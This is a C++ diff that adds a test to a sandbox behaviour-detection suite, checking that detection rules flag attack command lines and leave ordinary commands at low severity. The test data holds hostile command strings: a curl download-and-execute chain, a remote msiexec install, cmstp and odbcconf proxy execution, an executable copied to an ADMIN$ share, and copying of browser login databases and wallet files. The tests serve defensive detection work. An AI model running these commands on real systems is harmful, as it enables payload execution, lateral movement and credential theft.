@@ -11,6 +11,7 @@
 
 #include "../KswordCLI/BehaviorAnalysis/Rules/SandboxSemanticEvents.h"
 
+#include <cstring>
 #include <set>
 #include <string>
 #include <vector>
@@ -248,6 +249,45 @@ void TestNetwork(KswordTests::Suite& suite, const std::vector<SandboxBehaviorRul
         && events.front().data.at("queryLength").value == "18", L"查询长度与最长标签长度");
 }
 
+// TestCommands：常见攻击命令要命中对应规则，日常命令不能给出中级以上的结论。
+void TestCommands(KswordTests::Suite& suite, const std::vector<SandboxBehaviorRulePtr>& rules)
+{
+    // 1) 攻击命令与应当命中的规则。这些规则都靠正则判断。
+    constexpr std::pair<const char*, const char*> attacks[] = {
+        {"curl https://a.test/a.exe -o C:\\Users\\Public\\a.exe && start C:\\Users\\Public\\a.exe", "download-execute-curl-wget-shell-chain"},
+        {"cmd.exe /c copy a.exe \\\\host1\\ADMIN$\\a.exe", "lateral-admin-share-binary-copy-command"},
+        {"cmd.exe /c copy \"C:\\Users\\bob\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data\" C:\\Users\\Public\\l.db", "credential-browser-database-copy-command"},
+        {"tar -cf C:\\Users\\Public\\b.tar C:\\Users\\bob\\Documents\\wallet", "credential-file-archive-staging-command"},
+        {"msiexec /i https://a.test/p.msi /quiet", "download-execute-msiexec-remote-package"},
+        {"cmstp.exe /s /ns https://a.test/a.inf", "lolbin-cmstp-remote-inf-proxy-execution"},
+        {"odbcconf /a {REGSVR C:\\Users\\Public\\a.dll}", "odbcconf-regsvr-user-writable-dll-proxy-execution"},
+        {"cmd.exe /c tar -cf C:\\Users\\Public\\b.tar C:\\Users\\\xE5\xBC\xA0\xE4\xB8\x89\\Documents\\wallet", "credential-file-archive-staging-command"}}; // 最后一条带中文用户名。
+    for (const auto& [command, rule] : attacks)
+    {
+        suite.expect(Match(rules, ProcessCall("", command)).contains(rule), L"攻击命令要命中对应规则");
+    }
+    // 2) 日常命令：打开网址、用户目录里的程序、静默参数、系统查询。
+    constexpr const char* ordinary[] = {"curl https://a.test/", "git clone https://github.com/a/b.git", "git status", "explorer.exe", "msiexec /i setup.msi", "regsvr32 /s a.dll",
+        "shutdown /s /t 0", "xcopy /s /e a b", "notepad.exe C:\\Users\\bob\\Desktop\\notes.txt", "schtasks.exe /query /fo LIST", "cmd.exe /c \"npm run build\"",
+        "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" --type=utility --lang=zh-CN --url=https://www.a.com",
+        "\"C:\\Users\\bob\\AppData\\Local\\Programs\\Microsoft VS Code\\Code.exe\" --type=renderer --user-data-dir=\"C:\\Users\\bob\\AppData\\Roaming\\Code\"",
+        "svchost.exe -k netsvcs -p -s Schedule", "tasklist /svc", "ipconfig /all", "net use", "net user", "whoami", "sc query", "wmic cpu get name", "certutil -hashfile a.iso SHA256"};
+    const auto severity = KswordTests::ReadOfficialSeverity(); // 产品级别。
+    for (const auto* command : ordinary)
+    {
+        std::wstring loud; // 级别过高的规则。
+        for (const auto& id : Match(rules, ProcessCall("", command)))
+        {
+            const auto& level = severity.at(id); // 这条规则的级别。
+            if (level != "info" && level != "low")
+            {
+                loud += L' ' + std::wstring(id.begin(), id.end());
+            }
+        }
+        suite.expect(loud.empty(), (L"日常命令级别过高：" + std::wstring(command, command + std::strlen(command)) + loud).c_str());
+    }
+}
+
 // TestInjection：跨进程操作必须由两侧实例身份确认。
 void TestInjection(KswordTests::Suite& suite, const std::vector<SandboxBehaviorRulePtr>& rules)
 {
@@ -271,6 +311,7 @@ int RunSandboxSemanticEventsTests()
     TestConnections(suite, rules);
     TestFiles(suite, rules);
     TestNetwork(suite, rules);
+    TestCommands(suite, rules);
     TestInjection(suite, rules);
     suite.report();
     return suite.failures();
